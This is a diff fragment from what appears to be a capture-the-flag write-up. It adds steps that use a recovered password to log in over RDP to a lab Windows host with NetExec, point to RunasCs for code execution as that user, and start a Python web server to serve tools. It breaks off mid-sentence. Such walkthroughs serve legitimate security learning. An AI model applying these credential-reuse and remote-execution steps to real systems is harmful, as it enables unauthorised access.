@@ -272,3 +272,21 @@ PublicKeyFile: NO_PUBLIC_KEY
 
 Ill use this tool, simply by installing it with pipx and decoding the password
 
+These creds work on rdp
+
+```python
+❯❯❯ nxc rdp 10.129.2.111 -u sarah -p 'eHZGymcLkQnN7!'     
+RDP         10.129.2.111    3389   DARKTRUST        [*] Windows 11 / Server 2025 Build 26100 (name:DARKTRUST) (domain:DarkTrust) (nla:False)
+RDP         10.129.2.111    3389   DARKTRUST        [+] DarkTrust\sarah:eHZGymcLkQnN7! (Pwn3d!)
+```
+
+But RDP is very slow in my VM, so instead ill use runascs to get RCE as `sarah`
+
+https://github.com/antonioCoco/RunasCs
+
+```python
+❯❯❯ python3 -m http.server 80                       
+Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
+```
+
+Ill start a web
